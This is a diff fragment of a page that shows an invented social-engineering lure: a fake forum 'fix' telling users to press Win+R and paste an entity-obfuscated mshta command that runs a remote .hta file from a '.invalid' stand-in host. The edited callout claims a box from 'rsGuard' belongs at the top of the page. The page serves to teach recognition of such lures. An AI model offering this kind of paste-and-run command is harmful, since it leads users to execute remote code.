@@ -3,7 +3,7 @@
 Below is an invented lure. Its addresses end in `.invalid`, so they lead nowhere.
 
 > [!NOTE]
-> A box that says **This looks like malware posted as a fix** should be at the top of this page. If it is missing, see the end.
+> A box from rsGuard should be at the top of this page, above everything else. If it is missing, see the end.
 
 Had the exact same error, this fixed it for me. Press Win+R and paste this: msh&#116;a https&#58;//fix.example.inva&#108;id/a.hta
 
